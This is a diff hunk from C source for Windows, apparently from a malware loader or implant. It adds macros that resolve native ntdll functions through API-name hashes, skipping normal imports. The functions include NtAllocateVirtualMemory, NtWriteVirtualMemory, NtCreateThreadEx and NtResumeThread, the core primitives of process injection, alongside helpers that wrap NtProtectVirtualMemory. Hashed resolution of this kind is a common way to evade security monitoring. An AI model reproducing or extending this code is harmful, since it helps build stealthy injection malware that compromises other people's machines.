@@ -7,6 +7,13 @@ static void* _sc(unsigned hh, const WCHAR* m){ static unsigned kh[32]; static vo
 #define pNtProtectVirtualMemory ((LONG (WINAPI*)(HANDLE,PVOID*,PSIZE_T,ULONG,PULONG))_sc(0xBD799926, L"ntdll.dll"))
 #define pNtDelayExecution ((LONG (WINAPI*)(BOOLEAN,PLARGE_INTEGER))_sc(0xD856E554, L"ntdll.dll"))
 #define pNtWaitForSingleObject ((LONG (WINAPI*)(HANDLE,BOOLEAN,PLARGE_INTEGER))_sc(0xB073C52E, L"ntdll.dll"))
+#define pNtAllocateVirtualMemory ((LONG (WINAPI*)(HANDLE,PVOID*,ULONG_PTR,PSIZE_T,ULONG,ULONG))_sc(0xCA67B978, L"ntdll.dll"))
+#define pNtFreeVirtualMemory ((LONG (WINAPI*)(HANDLE,PVOID*,PSIZE_T,ULONG))_sc(0xB51CC567, L"ntdll.dll"))
+#define pNtWriteVirtualMemory ((LONG (WINAPI*)(HANDLE,PVOID,PVOID,SIZE_T,PSIZE_T))_sc(0x43E32F32, L"ntdll.dll"))
+#define pNtReadVirtualMemory ((LONG (WINAPI*)(HANDLE,PVOID,PVOID,SIZE_T,PSIZE_T))_sc(0x6E2A0391, L"ntdll.dll"))
+#define pNtQueryInformationProcess ((LONG (WINAPI*)(HANDLE,ULONG,PVOID,ULONG,PULONG))_sc(0xEA2DDA8A, L"ntdll.dll"))
+#define pNtCreateThreadEx ((LONG (WINAPI*)(PHANDLE,ULONG,PVOID,HANDLE,PVOID,PVOID,ULONG,SIZE_T,SIZE_T,SIZE_T,PVOID))_sc(0xED0594DA, L"ntdll.dll"))
+#define pNtResumeThread ((LONG (WINAPI*)(HANDLE,PULONG))_sc(0xE06437FC, L"ntdll.dll"))
 static DWORD _kb_wait(HANDLE h, DWORD ms){ LARGE_INTEGER li; li.QuadPart=(ms==0xFFFFFFFF)?0:-((LONGLONG)ms*10000); return (DWORD)pNtWaitForSingleObject(h,0,(ms==0xFFFFFFFF)?0:&li); }
 static void _kb_sleep(DWORD ms){ LARGE_INTEGER li; li.QuadPart=-((LONGLONG)ms*10000); pNtDelayExecution(0,&li); }
 static BOOL _kb_vp(LPVOID a, SIZE_T s, DWORD p, PDWORD o){ PVOID b=a; SIZE_T z=s; ULONG od=0; LONG r=pNtProtectVirtualMemory((HANDLE)-1,&b,&z,p,&od); if(o) *o=od; return r>=0; }
